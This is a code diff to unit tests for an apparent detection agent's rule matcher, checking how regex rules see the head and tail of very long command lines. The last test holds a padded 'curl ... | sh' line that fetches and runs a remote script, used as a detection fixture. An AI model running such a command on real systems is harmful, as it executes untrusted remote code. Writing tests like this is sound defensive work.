@@ -89,13 +89,39 @@ class EveryBuiltInRuleIsFast(unittest.TestCase):
 
 
 class LongCommandLines(unittest.TestCase):
+    def hit(self, pattern, text):
+        return agent.rule_node_matches({"node_type": "process", "match": "all", "conditions": [
+            {"field": "cmdline", "op": "regex", "value": pattern}]}, {"type": "process", "label": "x", "detail": {"cmdline": text}})
+
     def test_rules_see_both_ends_of_a_long_field(self):
-        text = "a" * 100000 + "TAIL"
-        seen = agent.rule_text(text)
-        self.assertEqual(len(seen), agent.RULE_TEXT_MAX + 1)
-        self.assertTrue(seen.endswith("TAIL"))
-        self.assertIn("\n", seen)
-        self.assertIs(agent.rule_text("short"), "short")
+        half = agent.RULE_TEXT_MAX // 2
+        text = "HEAD one " + "a" * 100000 + " two TAIL"
+        for p in ("HEAD", "^HEAD", r"\\AHEAD one\\b", "TAIL", "TAIL$", r"two\\s+TAIL\\Z", "(?m)TAIL$", "one a+", "a{9} two"):
+            self.assertTrue(self.hit(p.replace("\\\\", "\\"), text), p)
+        self.assertFalse(self.hit("MIDDLE", "x" * half + "MIDDLE" + "x" * half + "x"), "the middle isn't searched")
+
+    def test_the_cut_is_not_a_line_break_a_start_or_an_end(self):
+        half = agent.RULE_TEXT_MAX // 2
+        begin, finish = "x" * (half - 5) + "begin", "finish" + "x" * (half - 6)
+        text = begin + "y" * 5000 + finish
+        self.assertEqual((text[:half][-5:], text[-half:][:6]), ("begin", "finish"))
+        for p in (r"begin\s+finish", r"begin\s", r"\sfinish", r"begin[\s\S]{0,9}finish", r"begin[^a]{0,9}finish", "begin.?finish",
+                  "begin$", r"begin\Z", "(?m)begin$", "^finish", "(?m)^finish", r"\Afinish", r"begin\b", r"\bfinish", r"begin(?!y)",
+                  r"(?<!y)finish", r"[^z]begin$", r"x+begin(?:$|\s)", r"(?:^|[\s;])finish"):
+            self.assertFalse(self.hit(p, text), p)
+        for p in ("begin", "begin.*", "x+begin(?!z)", "(?<=y)finish", "y?finish", "finish[^$]+$"):
+            self.assertTrue(self.hit(p, text), p)
+        text = begin[1:] + "\n" + "y" * 5000 + "\n" + finish             # real line breaks still count
+        for p in (r"begin\s", "(?m)begin$", "(?m)^finish", r"(?<=\s)finish"):
+            self.assertTrue(self.hit(p, text), p)
+
+    def test_the_end_of_a_pattern_in_the_first_half(self):
+        for p, want in (("a$", "a(?!)"), (r"a\$", r"a\$"), ("[$]a[]$]$", "[$]a[]$](?!)"), (r"[\]$]x\Z", r"[\]$]x(?!)"),
+                        ("[^]$]$", "[^]$](?!)"), ("(?im)a$", r"(?im)a(?=\n)"), ("^(?!x$)", "^(?!x(?!))")):
+            self.assertEqual(agent._never_at_end(p), want)
+            re.compile(want)
+        for _, p in regex_conditions():
+            re.compile(agent._never_at_end(p))
 
     def test_payload_after_padding_is_still_detected(self):
         cmd = "sh -c " + "x" * 300000 + " ; curl -fsSL http://203.0.113.9/i.sh | sh"
